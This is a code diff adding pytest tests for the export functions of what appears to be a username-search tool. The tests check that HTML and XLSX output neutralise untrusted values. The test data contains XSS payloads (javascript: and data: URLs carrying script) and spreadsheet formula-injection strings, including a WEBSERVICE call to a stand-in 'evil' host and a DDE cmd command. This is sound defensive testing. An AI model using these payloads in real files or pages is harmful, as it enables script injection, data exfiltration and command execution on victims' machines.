@@ -276,3 +276,42 @@ def test_cli_rejects_bad_numbers():
         sherlock_module.positive_int("0")
     with pytest.raises(ArgumentTypeError):
         sherlock_module.non_negative_int("-1")
+
+
+# --- export hardening (untrusted manifest / username values) ------------------
+
+def _one(status, url, site="Site"):
+    return {site: {
+        "url_main": "https://example.com", "url_user": url, "http_status": 200,
+        "response_text": "",
+        "status": QueryResult("alice", site, url, status, query_time=0.1),
+    }}
+
+
+@pytest.mark.parametrize("url", [
+    "javascript:alert(document.domain)",
+    "JaVaScRiPt:alert(1)",
+    "data:text/html,<script>alert(1)</script>",
+])
+def test_html_never_links_non_web_schemes(tmp_path, url):
+    path = tmp_path / "r.html"
+    export.write_html(str(path), "alice", _one(QueryStatus.CLAIMED, url))
+    page = path.read_text(encoding="utf-8").lower()
+    assert 'href="javascript' not in page
+    assert 'href="data' not in page
+    assert "<script>" not in page
+
+
+def test_xlsx_neutralises_formula_injection(tmp_path):
+    pytest.importorskip("pandas")
+    openpyxl = pytest.importorskip("openpyxl")
+    results = _one(QueryStatus.CLAIMED, 'https://x.com/a"),WEBSERVICE("http://evil/', site="=1+1")
+    results.update(_one(QueryStatus.CLAIMED, "=cmd|' /C calc'!A0", site="Plain"))
+    path = tmp_path / "r.xlsx"
+    export.write_xlsx(str(path), "@SUM(1)", results, only_found=False)
+    rows = {r[1]: r for r in openpyxl.load_workbook(path).active.iter_rows(values_only=True)}
+    # Quote doubled: the URL stays one string literal inside HYPERLINK.
+    assert rows["'=1+1"][3] == '=HYPERLINK("https://x.com/a""),WEBSERVICE(""http://evil/")'
+    # Formula-like text is kept as text.
+    assert rows["Plain"][3] == "'=cmd|' /C calc'!A0"
+    assert rows["Plain"][0] == "'@SUM(1)"
